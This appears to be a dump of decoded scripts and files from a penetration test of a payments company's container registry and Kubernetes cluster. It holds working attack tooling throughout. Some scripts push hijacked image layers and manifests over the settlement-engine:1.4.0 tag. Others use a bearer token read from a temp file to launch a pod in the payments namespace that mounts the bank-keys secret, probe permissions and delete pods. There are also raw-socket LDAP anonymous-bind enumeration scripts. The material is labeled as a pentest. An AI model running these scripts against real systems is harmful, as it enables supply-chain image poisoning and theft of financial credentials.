+----------------------------------------------------------------------------------------
+{"created":"2026-12-05T06:53:20.65308109Z","architecture":"amd64","os":"linux","config":{"User":"10001","Env":["PATH=/usr/local/bin:/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin","LANG=C.UTF-8","GPG_KEY=7169605F62C751356D054A26A821E680E5FA6305","PYTHON_VERSION=3.12.16","PYTHON_SHA256=b5796915dc45ff745cfb4e990a7e7c93d6f546328a102ce31448d69ebc37575c"],"Cmd":["python","/app/settle.py"],"WorkingDir":"/app","Labels":{"io.buildah.version":"1.33.7","org.opencontainers.image.title":"settlement-engine","org.opencontainers.image.vendor":"Mizan Chain","org.opencontainers.image.version":"1.4.0"}},"rootfs":{"type":"layers","diff_ids":["sha256:54ae9782e24f4abba5eebc5cc388f983b590abb011b69f20e0e592240bb7a698","sha256:dc8af65e94dc68431087c659ec8fe872bd0554ddbfd8c82fdab7ce035d778857","sha256:e1beed03d15a898c7106b87ab2c37ddd392bd1f69b08600b6c886b5b80bc1ae6","sha256:7283aa26293991a17d79b1cdb1da7786e3242b5caa67439cec6964ee545ff2b8","sha256:75e835a79f36d90decf216bb96a156d99965e8a7d04d0c3b3a19540aa3207380","sha256:65a03ac13bfc45b3ec4b1e92462175314762ba1a67fb9ed5587f99d65db71866","sha256:e8a12b9712ab50d18a16db14aff014f16f0423886d704ad588f2ce6e601625de"]},"history":[{"created":"2026-11-23T00:00:00Z","created_by":"# debian.sh --arch 'amd64' out/ 'trixie' '@1795392000'","comment":"debuerreotype 0.17"},{"created":"2026-11-24T04:53:52.074554642Z","created_by":"ENV PATH=/usr/local/bin:/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin","comment":"buildkit.dockerfile.v0","empty_layer":true},{"created":"2026-11-24T04:53:52.074554642Z","created_by":"ENV LANG=C.UTF-8","comment":"buildkit.dockerfile.v0","empty_layer":true},{"created":"2026-11-24T04:53:52.074554642Z","created_by":"RUN /bin/sh -c set -eux; \tapt-get update; \tapt-get install -y --no-install-recommends \t\tca-certificates \t\tnetbase \t\ttzdata \t; \tapt-get dist-clean # buildkit","comment":"buildkit.dockerfile.v0"},{"created":"2026-11-24T04:53:52.074554642Z","created_by":"ENV GPG_KEY=7169605F62C751356D054A26A821E680E5FA6305","comment":"buildkit.dockerfile.v0","empty_layer":true},{"created":"2026-11-24T04:53:52.074554642Z","created_by":"ENV PYTHON_VERSION=3.12.16","comment":"buildkit.dockerfile.v0","empty_layer":true},{"created":"2026-11-24T04:53:52.074554642Z","created_by":"ENV PYTHON_SHA256=b5796915dc45ff745cfb4e990a7e7c93d6f546328a102ce31448d69ebc37575c","comment":"buildkit.dockerfile.v0","empty_layer":true},{"created":"2026-11-24T05:02:20.671353229Z","created_by":"RUN /bin/sh -c set -eux; \t\tsavedAptMark=\"$(apt-mark showmanual)\"; \tapt-get update; \tapt-get install -y --no-install-recommends \t\tdpkg-dev \t\tg++ \t\tgcc \t\tgnupg \t\tlibbluetooth-dev \t\tlibbz2-dev \t\tlibc6-dev \t\tlibdb-dev \t\tlibffi-dev \t\tlibgdbm-dev \t\tliblzma-dev \t\tlibncursesw5-dev \t\tlibreadline-dev \t\tlibsqlite3-dev \t\tlibssl-dev \t\tmake \t\ttk-dev \t\tuuid-dev \t\twget \t\txz-utils \t\tzlib1g-dev \t; \t\twget -O python.tar.xz \"https://www.python.org/ftp/python/${PYTHON_VERSION%%[a-z]*}/Python-$PYTHON_VERSION.tar.xz\"; \techo \"$PYTHON_SHA256 *python.tar.xz\" | sha256sum -c -; \twget -O python.tar.xz.asc \"https://www.python.org/ftp/python/${PYTHON_VERSION%%[a-z]*}/Python-$PYTHON_VERSION.tar.xz.asc\"; \tGNUPGHOME=\"$(mktemp -d)\"; export GNUPGHOME; \tgpg --batch --keyserver hkps://keys.openpgp.org --recv-keys \"$GPG_KEY\"; \tgpg --batch --verify python.tar.xz.asc python.tar.xz; \tgpgconf --kill all; \trm -rf \"$GNUPGHOME\" python.tar.xz.asc; \tmkdir -p /usr/src/python; \ttar --extract --directory /usr/src/python --strip-components=1 --file python.tar.xz; \trm python.tar.xz; \t\tcd /usr/src/python; \tgnuArch=\"$(dpkg-architecture --query DEB_BUILD_GNU_TYPE)\"; \t./configure \t\t--build=\"$gnuArch\" \t\t--enable-loadable-sqlite-extensions \t\t--enable-optimizations \t\t--enable-option-checking=fatal \t\t--enable-shared \t\t$(test \"${gnuArch%%-*}\" != 'riscv64' && echo '--with-lto') \t\t--with-ensurepip \t; \tnproc=\"$(nproc)\"; \tEXTRA_CFLAGS=\"$(dpkg-buildflags --get CFLAGS)\"; \tLDFLAGS=\"$(dpkg-buildflags --get LDFLAGS)\"; \tLDFLAGS=\"${LDFLAGS:-} -Wl,--strip-all\"; \tarch=\"$(dpkg --print-architecture)\"; arch=\"${arch##*-}\"; \tcase \"$arch\" in \t\tamd64|arm64) \t\t\tEXTRA_CFLAGS=\"${EXTRA_CFLAGS:-} -fno-omit-frame-pointer -mno-omit-leaf-frame-pointer\"; \t\t\t;; \t\ti386) \t\t\t;; \t\t*) \t\t\tEXTRA_CFLAGS=\"${EXTRA_CFLAGS:-} -fno-omit-frame-pointer\"; \t\t\t;; \tesac; \tmake -j \"$nproc\" \t\t\"EXTRA_CFLAGS=${EXTRA_CFLAGS:-}\" \t\t\"LDFLAGS=${LDFLAGS:-}\" \t; \trm python; \tmake -j \"$nproc\" \t\t\"EXTRA_CFLAGS=${EXTRA_CFLAGS:-}\" \t\t\"LDFLAGS=${LDFLAGS:-} -Wl,-rpath='\\$\\$ORIGIN/../lib'\" \t\tpython \t; \tmake install; \t\tcd /; \trm -rf /usr/src/python; \t\tfind /usr/local -depth \t\t\\( \t\t\t\\( -type d -a \\( -name test -o -name tests -o -name idle_test \\) \\) \t\t\t-o \\( -type f -a \\( -name '*.pyc' -o -name '*.pyo' -o -name 'libpython*.a' \\) \\) \t\t\\) -exec rm -rf '{}' + \t; \t\tldconfig; \t\tapt-mark auto '.*' > /dev/null; \tapt-mark manual $savedAptMark; \tfind /usr/local -type f -executable -not \\( -name '*tkinter*' \\) -exec ldd '{}' ';' \t\t| awk '/=>/ { so = $(NF-1); if (index(so, \"/usr/local/\") == 1) { next }; gsub(\"^/(usr/)?\", \"\", so); printf \"*%s\\n\", so }' \t\t| sort -u \t\t| xargs -rt dpkg-query --search \t\t| awk 'sub(\":$\", \"\", $1) { print $1 }' \t\t| sort -u \t\t| xargs -r apt-mark manual \t; \tapt-get purge -y --auto-remove -o APT::AutoRemove::RecommendsImportant=false; \tapt-get dist-clean; \t\texport PYTHONDONTWRITEBYTECODE=1; \tpython3 --version; \tpip3 --version # buildkit","comment":"buildkit.dockerfile.v0"},{"created":"2026-11-24T05:02:20.803590292Z","created_by":"RUN /bin/sh -c set -eux; \tfor src in idle3 pip3 pydoc3 python3 python3-config; do \t\tdst=\"$(echo \"$src\" | tr -d 3)\"; \t\t[ -s \"/usr/local/bin/$src\" ]; \t\t[ ! -e \"/usr/local/bin/$dst\" ]; \t\tln -svT \"$src\" \"/usr/local/bin/$dst\"; \tdone # buildkit","comment":"buildkit.dockerfile.v0"},{"created":"2026-11-24T05:02:20.803590292Z","created_by":"CMD [\"python3\"]","comment":"buildkit.dockerfile.v0","empty_layer":true},{"created":"2026-12-05T06:53:14.460593271Z","created_by":"/bin/sh -c #(nop) LABEL org.opencontainers.image.title=\"settlement-engine\" org.opencontainers.image.version=\"1.4.0\"       org.opencontainers.image.vendor=\"Mizan Chain\"","comment":"FROM docker.io/library/python:3.12-slim","empty_layer":true},{"created":"2026-12-05T06:53:19.047485408Z","created_by":"/bin/sh -c pip install --no-cache-dir \"psycopg[binary]==3.2.*\" \"smbprotocol==1.*\"","comment":"FROM b25b6443922a"},{"created":"2026-12-05T06:53:19.76227046Z","created_by":"/bin/sh -c #(nop) WORKDIR /app","comment":"FROM 289a330f09a0","empty_layer":true},{"created":"2026-12-05T06:53:20.207891107Z","created_by":"/bin/sh -c #(nop) COPY file:0656a1827121c7af5a16e16bfcb86bfb119795cd37fbc590de55cb0f4f15cb84 in /app/settle.py ","comment":"FROM cc6ec3c2130b"},{"created":"2026-12-05T06:53:20.450127569Z","created_by":"/bin/sh -c #(nop) USER 10001","comment":"FROM 61ce519bcf9a","empty_layer":true},{"created":"2026-12-05T06:53:20.653464713Z","created_by":"/bin/sh -c #(nop) CMD [\"python\", \"/app/settle.py\"]","comment":"FROM 9de884fd63bc","empty_layer":true},{"created":"2026-12-06T23:34:00Z","created_by":"COPY app/settle.py # hijack layer (pentest)"}]}
+
+========================================================================================
+### chk.b64  (797 b64 -> 596 raw bytes, type=other)
+----------------------------------------------------------------------------------------
+#!/bin/sh
+U=http://10.10.3.11:30500/v2/mizan/settlement-engine
+curl -s -m 10 -D /tmp/h2a -o /tmp/m2c -H 'Accept: application/vnd.docker.distribution.manifest.v2+json' $U/manifests/1.4.0
+echo "GETMAN=$(head -1 /tmp/h2a | tr -d '\r')"
+grep -i '^Docker-Content-Digest' /tmp/h2a | tr -d '\r'
+sha256sum /tmp/m2c | cut -d' ' -f1
+python3 - <<'PY'
+import json
+d=json.load(open('/tmp/m2c'))
+print('LAYERS',len(d['layers']))
+print('LAST',d['layers'][-1]['digest'],d['layers'][-1]['size'])
+PY
+echo TAGS; curl -s -m 10 $U/tags/list; echo
+echo CATALOG; curl -s -m 10 http://10.10.3.11:30500/v2/_catalog; echo
+
+========================================================================================
+### cp.b64  (361 b64 -> 270 raw bytes, type=other)
+----------------------------------------------------------------------------------------
+#!/bin/sh
+curl -sk -m 15 -H "Authorization: Bearer $(cat /tmp/tok252.txt)" -H 'Content-Type: application/json' --data-binary @/tmp/pod.json -o /tmp/post.out -w 'POSTPOD=%{http_code}' https://10.10.3.10:6443/api/v1/namespaces/payments/pods
+echo
+head -c 600 /tmp/post.out
+
+========================================================================================
+### d.b64  (308 b64 -> 231 raw bytes, type=other)
+----------------------------------------------------------------------------------------
+#!/bin/sh
+curl -sk -m 10 -X DELETE -H "Authorization: Bearer $(cat /tmp/tok252.txt)" -o /dev/null -w 'DEL=%{http_code}\n' https://10.10.3.10:6443/api/v1/namespaces/payments/pods/pentest-hijack-check
+sleep 3
+sh /tmp/cp.sh | head -3
+
+========================================================================================
+### e.b64  (776 b64 -> 581 raw bytes, type=other)
+----------------------------------------------------------------------------------------
+#!/bin/sh
+curl -sk -m 10 -H "Authorization: Bearer $(cat /tmp/tok252.txt)" https://10.10.3.10:6443/api/v1/namespaces/payments/pods/pentest-hijack-check -o /tmp/pe.json
+grep -o '"imagePullPolicy": "[^"]*"' /tmp/pe.json | head -1
+grep -o '"imageID": "[^"]*"' /tmp/pe.json | head -1
+grep -o '"containerID": "[^"]*"' /tmp/pe.json | head -1
+grep -o '"exitCode": [0-9]*' /tmp/pe.json | head -1
+curl -sk -m 10 -X DELETE -H "Authorization: Bearer $(cat /tmp/tok252.txt)" -o /dev/null -w 'DEL_POD=%{http_code}\n' https://10.10.3.10:6443/api/v1/namespaces/payments/pods/pentest-hijack-check
+
+========================================================================================
+### f.b64  (400 b64 -> 299 raw bytes, type=other)
+----------------------------------------------------------------------------------------
+#!/bin/sh
+U=http://10.10.3.11:30500/v2/mizan/settlement-engine
+curl -s -m 10 -D /tmp/fh -o /tmp/fm -H 'Accept: application/vnd.oci.image.manifest.v1+json' $U/manifests/1.4.0
+tr -d '\r' </tmp/fh | grep -Ei '^HTTP/|Docker-Content-Digest'
+sha256sum /tmp/fm | cut -d' ' -f1
+grep -c 'b2ac\|fb50' /tmp/fm
+
+========================================================================================
+### l2.b64  (1396 b64 -> 1045 raw bytes, type=other)
+----------------------------------------------------------------------------------------
+import socket,sys,base64,time
+def L(n):
+    if n<128: return bytes([n])
+    b=n.to_bytes((n.bit_length()+7)//8,'big'); return bytes([0x80|len(b)])+b
+def T(tag,val): return bytes([tag])+L(len(val))+val
+def I(n): return T(0x02,n.to_bytes(max(1,(n.bit_length()+7)//8),'big'))
+def S(s): return T(0x04,s.encode())
+def E(n): return T(0x0a,bytes([n]))
+host=sys.argv[1]; port=int(sys.argv[2])
+s=socket.socket(); s.settimeout(5); s.connect((host,port))
+s.sendall(T(0x30,I(1)+T(0x60,I(3)+S('')+T(0x80,b''))))
+time.sleep(0.5)
+try: print('BINDRESP',base64.b64encode(s.recv(4096)).decode())
+except Exception as e: print('BINDERR',e)
+req=T(0x63,S('')+E(0)+E(0)+E(0)+E(0)+T(0x01,b'\x00')+T(0x87,b'objectClass')+T(0x30,b''))
+s.sendall(T(0x30,I(2)+req)); print('SENT',len(req))
+end=time.time()+6
+while time.time()<end:
+    try:
+        d=s.recv(65536)
+        if not d: print('CLOSED'); break
+        print('CHUNK',len(d),base64.b64encode(d).decode())
+    except socket.timeout: print('TIMEOUT'); break
+    except Exception as e: print('ERR',e); break
+s.close()
+
+========================================================================================
+### ld.b64  (5308 b64 -> 3979 raw bytes, type=other)
+----------------------------------------------------------------------------------------
+import socket,sys,base64,time,ssl
+
+def L(n):
+    if n<128: return bytes([n])
+    b=n.to_bytes((n.bit_length()+7)//8,'big'); return bytes([0x80|len(b)])+b
+def T(tag,val): return bytes([tag])+L(len(val))+val
+def I(n): return T(0x02, n.to_bytes(max(1,(n.bit_length()+7)//8),'big'))
+def S(s): return T(0x04, s.encode())
+def BOOL(v): return T(0x01, b'\xff' if v else b'\x00')
+def E(n): return T(0x0a, n.to_bytes(1,'big'))
+
+def parse_filter(f):
+    f=f.strip()
+    if f.startswith('(&'):
+        return T(0xa0, b''.join(parse_filter(p) for p in split_parts(f[2:-1])))
+    if f.startswith('(|'):
+        return T(0xa1, b''.join(parse_filter(p) for p in split_parts(f[2:-1])))
+    if f.startswith('(') and f.endswith(')'): return parse_filter(f[1:-1])
+    a,v=f.split('=',1)
+    if v=='*': return T(0x87, a.encode())
+    return T(0xa3, S(a)+S(v))
+def split_parts(s):
+    out=[];d=0;cur=''
+    for ch in s:
+        cur+=ch
+        if ch=='(': d+=1
+        elif ch==')':
+            d-=1
+            if d==0: out.append(cur);cur=''
+    return out
+
+def ber(b,i):
+    tag=b[i]; i+=1; n=b[i]; i+=1
+    if n&0x80:
+        k=n&0x7f; n=int.from_bytes(b[i:i+k],'big'); i+=k
+    return tag, b[i:i+n], i+n
+
+def ldap(host,port,base,filt,attrs,scope=0,size=2000,timeout=6,user='',pw=''):
+    s=socket.socket(); s.settimeout(timeout); s.connect((host,port))
+    if port in (636,3269):
+        s=ssl._create_unverified_context().wrap_socket(s, server_hostname=host)
+    s.sendall(T(0x30, I(1)+T(0x60, I(3)+S(user)+T(0x80,pw.encode()))))
+    time.sleep(0.3)
+    try: b=s.recv(4096)
+    except Exception: b=b''
+    yield ('BIND', b)
+    req=T(0x63, S(base)+E(scope)+E(0)+I(size)+I(10)+BOOL(False)+parse_filter(filt)+T(0x30, b''.join(S(a) for a in attrs)))
+    s.sendall(T(0x30, I(2)+req))
+    buf=b''
+    end=time.time()+timeout
+    while time.time()<end:
+        try:
+            d=s.recv(65536)
+            if not d: break
+            buf+=d
+            while True:
+                if len(buf)<2: break
+                try: t,val,used=ber(buf,0)
+                except Exception: used=0
+                if not used: break
+                yield ('MSG', buf[:used]); buf=buf[used:]
+        except socket.timeout: break
+        except Exception: break
+    s.close()
+
+if __name__=='__main__':
+    hp=sys.argv[1].split(':'); host=hp[0]; port=int(hp[1]) if len(hp)>1 else 389; base=sys.argv[2]; filt=sys.argv[3]; attrs=sys.argv[4].split(',') if len(sys.argv)>4 and sys.argv[4] else []
+    scope=int(sys.argv[5]) if len(sys.argv)>5 else 0
+    user=sys.argv[6] if len(sys.argv)>6 else ''
+    pw=sys.argv[7] if len(sys.argv)>7 else ''
+    for kind,data in ldap(host,port,base,filt,attrs,scope,user=user,pw=pw):
+        if kind=='BIND':
+            print('BIND_RESP', base64.b64encode(data).decode()[:200]); continue
+        try: t,msg,_=ber(data,0)
+        except Exception as e:
+            print('PARSE_ERR',e); continue
+        try:
+            t1,mid,i=ber(msg,0); t2,op,i=ber(msg,i)
+        except Exception as e:
+            print('HDR_ERR',e); continue
+        if t2==0x64:
+            j=0; tdn,dn,j=ber(op,0)
+            print('ENTRY', dn.decode(errors='replace'))
+            try: tseq,seq,j=ber(op,j)
+            except Exception: continue
+            k=0
+            while k < len(seq):
+                try: ta,a,k=ber(seq,k)
+                except Exception: break
+                m=0
+                try: tat,at,m=ber(a,0)
+                except Exception: continue
+                while m < len(a):
+                    try: tv,v,m=ber(a,m)
+                    except Exception: break
+                    print('VAL', at.decode(errors='replace'), base64.b64encode(v).decode())
+        elif t2==0x65:
+            j=0; trc,rc,j=ber(op,0); tmd,md,j=ber(op,j); tdg,diag,j=ber(op,j)
+            print('DONE', int.from_bytes(rc,'big'), diag.decode(errors='replace')[:120])
+        elif t2==0x73:
+            print('REFERRAL', base64.b64encode(op).decode())
+        else:
+            print('OP', hex(t2))
+
+========================================================================================
+### m.b64  (1796 b64 -> 1346 raw bytes, type=other)
+----------------------------------------------------------------------------------------
+{"schemaVersion":2,"mediaType":"application/vnd.oci.image.manifest.v1+json","config":{"mediaType":"application/vnd.oci.image.config.v1+json","digest":"sha256:3232f70346eae186c02bea42ab0592b0a11d6d132a752a17c183850545649e25","size":7319},"layers":[{"mediaType":"application/vnd.oci.image.layer.v1.tar+gzip","digest":"sha256:d3fac407115b5d11f807b18b511127604165b42a756ddacb1ac6c68b01d0814b","size":31858760},{"mediaType":"application/vnd.oci.image.layer.v1.tar+gzip","digest":"sha256:0f30ada3674dccc5893e5d93844e6e0929089c97374d673411cbd3a64d090dd9","size":1328132},{"mediaType":"application/vnd.oci.image.layer.v1.tar+gzip","digest":"sha256:c9988c30530f6a7a96b47b37693121affbce77ebf5ab18af042f06f31673da9d","size":12556391},{"mediaType":"application/vnd.oci.image.layer.v1.tar+gzip","digest":"sha256:1adf4e8e979d532b75f3abbfafa7556e2a0d90748186a6de9524041fc39fd159","size":268},{"mediaType":"application/vnd.oci.image.layer.v1.tar+gzip","digest":"sha256:b8572dca7125c43aa08c5210e5e9ba2fd4bc2f625a638e7eac171ca90167c63a","size":15478432},{"mediaType":"application/vnd.oci.image.layer.v1.tar+gzip","digest":"sha256:9d58a28b5f97468b42fb240a9ae47a824e60f3575c859a4d7ca90b8639042555","size":1550},{"mediaType":"application/vnd.oci.image.layer.v1.tar+gzip","digest":"sha256:46d26dd07acf0071e5821f6de2e4e67c2d4730a7e2fbe3e146e4cd1c38b008b4","size":358}]}
+
+========================================================================================
+### m3.b64  (1796 b64 -> 1346 raw bytes, type=other)
+----------------------------------------------------------------------------------------
+{"schemaVersion":2,"mediaType":"application/vnd.oci.image.manifest.v1+json","config":{"mediaType":"application/vnd.oci.image.config.v1+json","digest":"sha256:a4752a39ff6c6856cea911f331c52fcddae14ef7785d1f8a74d2d24cfee806da","size":7332},"layers":[{"mediaType":"application/vnd.oci.image.layer.v1.tar+gzip","digest":"sha256:d3fac407115b5d11f807b18b511127604165b42a756ddacb1ac6c68b01d0814b","size":31858760},{"mediaType":"application/vnd.oci.image.layer.v1.tar+gzip","digest":"sha256:0f30ada3674dccc5893e5d93844e6e0929089c97374d673411cbd3a64d090dd9","size":1328132},{"mediaType":"application/vnd.oci.image.layer.v1.tar+gzip","digest":"sha256:c9988c30530f6a7a96b47b37693121affbce77ebf5ab18af042f06f31673da9d","size":12556391},{"mediaType":"application/vnd.oci.image.layer.v1.tar+gzip","digest":"sha256:1adf4e8e979d532b75f3abbfafa7556e2a0d90748186a6de9524041fc39fd159","size":268},{"mediaType":"application/vnd.oci.image.layer.v1.tar+gzip","digest":"sha256:b8572dca7125c43aa08c5210e5e9ba2fd4bc2f625a638e7eac171ca90167c63a","size":15478432},{"mediaType":"application/vnd.oci.image.layer.v1.tar+gzip","digest":"sha256:9d58a28b5f97468b42fb240a9ae47a824e60f3575c859a4d7ca90b8639042555","size":1550},{"mediaType":"application/vnd.oci.image.layer.v1.tar+gzip","digest":"sha256:b2ac629825779eaee8debb8fff8ce02672af91c482b2cfc3c15b16d151c76ffd","size":360}]}
+
+========================================================================================
+### m4.b64  (1796 b64 -> 1346 raw bytes, type=other)
+----------------------------------------------------------------------------------------
+{"schemaVersion":2,"mediaType":"application/vnd.oci.image.manifest.v1+json","config":{"mediaType":"application/vnd.oci.image.config.v1+json","digest":"sha256:f76e3c3e0605f71798b7d14a5b34c36a6a887743d653dcb63a4f82a1383e35a5","size":7326},"layers":[{"mediaType":"application/vnd.oci.image.layer.v1.tar+gzip","digest":"sha256:d3fac407115b5d11f807b18b511127604165b42a756ddacb1ac6c68b01d0814b","size":31858760},{"mediaType":"application/vnd.oci.image.layer.v1.tar+gzip","digest":"sha256:0f30ada3674dccc5893e5d93844e6e0929089c97374d673411cbd3a64d090dd9","size":1328132},{"mediaType":"application/vnd.oci.image.layer.v1.tar+gzip","digest":"sha256:c9988c30530f6a7a96b47b37693121affbce77ebf5ab18af042f06f31673da9d","size":12556391},{"mediaType":"application/vnd.oci.image.layer.v1.tar+gzip","digest":"sha256:1adf4e8e979d532b75f3abbfafa7556e2a0d90748186a6de9524041fc39fd159","size":268},{"mediaType":"application/vnd.oci.image.layer.v1.tar+gzip","digest":"sha256:b8572dca7125c43aa08c5210e5e9ba2fd4bc2f625a638e7eac171ca90167c63a","size":15478432},{"mediaType":"application/vnd.oci.image.layer.v1.tar+gzip","digest":"sha256:9d58a28b5f97468b42fb240a9ae47a824e60f3575c859a4d7ca90b8639042555","size":1550},{"mediaType":"application/vnd.oci.image.layer.v1.tar+gzip","digest":"sha256:ba890ce33ab6b0ee1a935dcb0de4e1d3db18357b738104118a0fe5fb2caebc28","size":426}]}
+
+========================================================================================
+### n.b64  (2556 b64 -> 1916 raw bytes, type=gzip)
+----------------------------------------------------------------------------------------
+[gzip -> 30720 bytes]
+[tar members]:
+    artx_03ce6f00.txt
+    artx_06e48a18.txt
+    artx_0b39c5.txt
+    artx_1090affa.txt
+    artx_116416.txt
+    artx_194ba3fc.txt
+    artx_19bf7f08.txt
+    artx_1b29eab8.txt
+    artx_3f10.txt
+    artx_59759aa8.txt
+    artx_5e0a6bee.txt
+    artx_5ef94e1e.txt
+    artx_60dd5f2c.txt
+    artx_7f6d8766.txt
+    artx_854acbd7.txt
+    artx_89cf52e1.txt
+    artx_8abba7d2.txt
+    artx_96e7010e.txt
+    artx_a0667972.txt
+    artx_b3dc2b.txt
+    artx_b9457be2.txt
+    artx_d2e7d46e.txt
+    artx_da2026f3.txt
+    artx_da87d99f.txt
+    artx_dcb34f.txt
+    artx_e3fca020.txt
+    artx_f595fa1e.txt
+========================================================================================
+### pl.b64  (965 b64 -> 722 raw bytes, type=other)
+----------------------------------------------------------------------------------------
+#!/bin/sh
+curl -sk -m 10 -H "Authorization: Bearer $(cat /tmp/tok252.txt)" https://10.10.3.10:6443/api/v1/namespaces/payments/pods/pentest-hijack-check -o /tmp/podst.json
+python3 - <<'PY'
+import json
+d=json.load(open('/tmp/podst.json'))
+st=d.get('status',{})
+print('PHASE=',st.get('phase'),'START=',st.get('startTime'),'NODE=',d['spec'].get('nodeName'))
+for c in st.get('containerStatuses',[]):
+    print('C=',c.get('name'),'READY=',c.get('ready'),'IMAGE=',c.get('image'),'IMAGEID=',str(c.get('imageID'))[:60],'RESTART=',c.get('restartCount'))
+    print('STATE=',json.dumps(c.get('state'))[:400])
+for c in st.get('conditions',[]): print('COND',c.get('type'),c.get('status'),c.get('reason'),str(c.get('message'))[:120])
+PY
+
+========================================================================================
+### pod.b64  (665 b64 -> 498 raw bytes, type=other)
+----------------------------------------------------------------------------------------
+{"apiVersion":"v1","kind":"Pod","metadata":{"name":"pentest-hijack-check","namespace":"payments","labels":{"app":"pentest-hijack-check"}},"spec":{"restartPolicy":"Never","terminationGracePeriodSeconds":5,"containers":[{"name":"settle","image":"registry.corp.mizanchain.com:30500/mizan/settlement-engine:1.4.0","imagePullPolicy":"Always","volumeMounts":[{"name":"bank","mountPath":"/keys","readOnly":true}]}],"volumes":[{"name":"bank","secret":{"secretName":"settlement-bank","defaultMode":420}}]}}
+
+========================================================================================
+### r.b64  (37 b64 -> 2 raw bytes, type=other)
+----------------------------------------------------------------------------------------
+[non-text binary]
+========================================================================================
+### rb.b64  (601 b64 -> 448 raw bytes, type=other)
+----------------------------------------------------------------------------------------
+#!/bin/sh
+T=$(cat /tmp/tok252.txt)
+curl -sk -m 10 -o /dev/null -w 'GET-ns-payments=%{http_code}\n' -H "Authorization: Bearer $T" https://10.10.3.10:6443/api/v1/namespaces/payments
+curl -sk -m 10 -H "Authorization: Bearer $T" -H 'Content-Type: application/json' -d '{"apiVersion":"authorization.k8s.io/v1","kind":"SelfSubjectRulesReview","spec":{"namespace":"payments"}}' https://10.10.3.10:6443/apis/authorization.k8s.io/v1/selfsubjectrulesreviews
+
+========================================================================================
+### s.b64  (1260 b64 -> 944 raw bytes, type=other)
+----------------------------------------------------------------------------------------
+#!/bin/sh
+cdg=sha256:3232f70346eae186c02bea42ab0592b0a11d6d132a752a17c183850545649e25
+LOC=$(curl -s -m 8 -D - -o /dev/null -X POST http://10.10.3.11:30500/v2/mizan/settlement-engine/blobs/uploads/ | tr -d '\r' | sed -n 's/^[Ll]ocation: //p')
+echo "LOCLEN=${#LOC}"
+curl -s -m 30 -o /tmp/pc.txt -w 'PUTCFG=%{http_code}\n' -X PUT -H 'Content-Type: application/octet-stream' "$LOC&digest=$cdg" --data-binary @/tmp/cfg2.json
+cat /tmp/pc.txt; echo
+curl -s -m 20 -o /tmp/pm.txt -w 'PUTMAN=%{http_code}\n' -X PUT -H 'Content-Type: application/vnd.oci.image.manifest.v1+json' --data-binary @/tmp/man2.json http://10.10.3.11:30500/v2/mizan/settlement-engine/manifests/1.4.0
+cat /tmp/pm.txt; echo
+curl -s -m 10 -D /tmp/mh3 -o /tmp/m3v -H 'Accept: application/vnd.oci.image.manifest.v1+json' http://10.10.3.11:30500/v2/mizan/settlement-engine/manifests/1.4.0
+grep -iE '^HTTP/|Docker-Content-Digest' /tmp/mh3 | tr -d '\r'
+sha256sum /tmp/m3v | cut -d' ' -f1
+
+========================================================================================
+### s3.b64  (1272 b64 -> 954 raw bytes, type=other)
+----------------------------------------------------------------------------------------
+#!/bin/sh
+LD=sha256:b2ac629825779eaee8debb8fff8ce02672af91c482b2cfc3c15b16d151c76ffd
+CD=sha256:a4752a39ff6c6856cea911f331c52fcddae14ef7785d1f8a74d2d24cfee806da
+U=http://10.10.3.11:30500/v2/mizan/settlement-engine
+up() { LOC=$(curl -s -m 8 -D - -o /dev/null -X POST $U/blobs/uploads/ | tr -d '\r' | sed -n 's/^[Ll]ocation: //p'); curl -s -m 60 -o /tmp/p.out -w "PUT$1=%{http_code}\n" -X PUT -H 'Content-Type: application/octet-stream' "$LOC&digest=$2" --data-binary @"$3"; cat /tmp/p.out; echo; }
+up LAYER $LD /tmp/hj/layer3.tgz
+up CFG $CD /tmp/cfg3.json
+curl -s -m 20 -o /tmp/m3r -w 'PUTMAN=%{http_code}\n' -X PUT -H 'Content-Type: application/vnd.oci.image.manifest.v1+json' --data-binary @/tmp/man3.json $U/manifests/1.4.0
+cat /tmp/m3r; echo
+curl -s -m 10 -D /tmp/mh4 -o /tmp/m4v -H 'Accept: application/vnd.oci.image.manifest.v1+json' $U/manifests/1.4.0
+grep -iE '^HTTP/|Docker-Content-Digest' /tmp/mh4 | tr -d '\r'
+sha256sum /tmp/m4v | cut -d' ' -f1
+
+========================================================================================
+### s4.b64  (1272 b64 -> 954 raw bytes, type=other)
+----------------------------------------------------------------------------------------
+#!/bin/sh
+LD=sha256:ba890ce33ab6b0ee1a935dcb0de4e1d3db18357b738104118a0fe5fb2caebc28
+CD=sha256:f76e3c3e0605f71798b7d14a5b34c36a6a887743d653dcb63a4f82a1383e35a5
+U=http://10.10.3.11:30500/v2/mizan/settlement-engine
+up() { LOC=$(curl -s -m 8 -D - -o /dev/null -X POST $U/blobs/uploads/ | tr -d '\r' | sed -n 's/^[Ll]ocation: //p'); curl -s -m 60 -o /tmp/p.out -w "PUT$1=%{http_code}\n" -X PUT -H 'Content-Type: application/octet-stream' "$LOC&digest=$2" --data-binary @"$3"; cat /tmp/p.out; echo; }
+up LAYER $LD /tmp/hj/layer4.tgz
+up CFG $CD /tmp/cfg4.json
+curl -s -m 20 -o /tmp/m4r -w 'PUTMAN=%{http_code}\n' -X PUT -H 'Content-Type: application/vnd.oci.image.manifest.v1+json' --data-binary @/tmp/man4.json $U/manifests/1.4.0
+cat /tmp/m4r; echo
+curl -s -m 10 -D /tmp/mh5 -o /tmp/m5v -H 'Accept: application/vnd.oci.image.manifest.v1+json' $U/manifests/1.4.0
+grep -iE '^HTTP/|Docker-Content-Digest' /tmp/mh5 | tr -d '\r'
+sha256sum /tmp/m5v | cut -d' ' -f1
+
+========================================================================================
+### u.b64  (368 b64 -> 275 raw bytes, type=other)
+----------------------------------------------------------------------------------------
+#!/bin/sh
+curl -sk -m 10 -H "Authorization: Bearer $(cat /tmp/tok252.txt)" https://10.10.3.10:6443/api/v1/namespaces/payments/pods/pentest-hijack-check -o /tmp/podst.json
+grep -o '"uid": "[^"]*"' /tmp/podst.json | head -1
+grep -o '"phase": "[^"]*"' /tmp/podst.json | head -1
+
